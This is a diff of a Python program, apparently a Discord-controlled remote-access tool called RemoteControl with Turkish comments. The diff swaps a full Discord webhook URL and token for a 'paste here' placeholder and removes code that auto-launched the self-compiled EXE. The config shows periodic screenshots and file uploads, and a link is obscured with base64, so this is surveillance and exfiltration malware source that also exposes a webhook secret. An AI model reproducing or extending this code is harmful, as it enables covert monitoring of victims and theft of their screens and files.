@@ -21,7 +21,7 @@ _yt_encoded = "aHR0cHM6Ly93d3cueW91dHViZS5jb20vQGJyeGZlYXI="
 YT_LINK = base64.b64decode(_yt_encoded).decode("utf-8")
 
 # webhook URL gelcek
-WEBHOOK_URL = "https://discord.com/api/webhooks/1547555761918451772/Oq1ntTZnv-iayH8iXpZXMGrskaVLGXApn7f06vrShNbid-gn_FdHCvYVjyyrp-wBFlyH"
+WEBHOOK_URL = "BURAYA YAPIŞTIR"
 CONFIG = {
     "screenshot_interval": 5,
     "max_file_size": 8 * 1024 * 1024,
@@ -549,11 +549,8 @@ def is_compiled():
 
 if __name__ == "__main__":
     if not is_compiled():
-        # İlk çalıştırma: kendini EXE'ye derle ve derlenmiş EXE'yi başlat
+        # İlk çalıştırma: sadece kendini EXE'ye derle, kod ÇALIŞTIRMA
         build_exe()
-        exe_path = os.path.join(os.path.dirname(os.path.abspath(sys.argv[0])), "RemoteControl.exe")
-        if os.path.exists(exe_path):
-            subprocess.Popen([exe_path], shell=True)
         sys.exit(0)
     else:
         rc = RemoteControl()
